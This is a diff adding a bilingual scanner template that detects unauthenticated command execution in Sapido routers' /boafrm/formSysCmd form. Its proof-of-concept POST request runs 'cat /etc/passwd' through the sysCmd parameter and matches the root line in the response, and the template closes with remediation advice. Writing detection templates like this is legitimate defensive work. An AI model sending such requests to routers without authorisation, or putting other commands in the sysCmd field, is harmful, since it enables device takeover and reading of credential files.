@@ -1,0 +1,73 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-xopc-sapido-boafrm-formsyscmd-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /boafrm/formSysCmd
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: sysCmd=cat+%2Fetc%2Fpasswd&apply=Apply&submit-url=%2Fsyscmd.htm&msg=
+    AdditionalParams: ''
+    Remark: 利用系统命令表单执行 cat /etc/passwd，结果回显在页面中
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: status
+    Condition: contains
+    Content: '200'
+    Logic: ''
+    SpecialRules: []
+  - MatchType: regex
+    ResponseIndex: 0
+    Target: body
+    Condition: regex
+    Content: 'root:.*?:[0-9]*:[0-9]*:'
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: ''
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: []
+Tags: [rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Sapido 多款路由器 boafrm/formSysCmd 未授权远程命令执行
+    Description: |
+      Sapido BR261C/BR270N 等多款路由器的 /boafrm/formSysCmd 系统命令执行表单
+      未做鉴权，sysCmd 参数内容被直接作为 shell 命令执行并回显到页面。
+      判定依据（**强特征回显**）：执行 cat /etc/passwd 后响应正文正则命中
+      root:...:0:0:（passwd 文件 root 行专属格式），只有命令真的执行才回显，
+      误报率极低。
+      已知边界：仅执行 cat /etc/passwd 无害命令；非该型号固件（formSysCmd 路由
+      不存在）会漏报。
+    Solution: |
+      升级路由器固件到官方最新版本；firmware 层对 formSysCmd 表单增加鉴权，
+      管理界面仅暴露在内网。
+  en:
+    Name: Sapido Routers boafrm/formSysCmd Unauthenticated Remote Command Execution
+    Description: |
+      The /boafrm/formSysCmd system-command form of Sapido BR261C/BR270N and similar
+      routers has no authentication; the sysCmd parameter is executed as a shell command
+      and echoed to the page.
+      Detection (strong echo): running cat /etc/passwd makes the body match the regex
+      root:...:0:0: — the dedicated root line format of the passwd file, echoed only when
+      the command actually runs, so false positives are minimal.
+      Known limits: only the harmless cat /etc/passwd command is run; firmwares without
+      the formSysCmd route will be missed.
+    Solution: |
+      Upgrade router firmware to the latest official build; add authentication to the
+      formSysCmd form at the firmware level and keep the admin UI internal only.
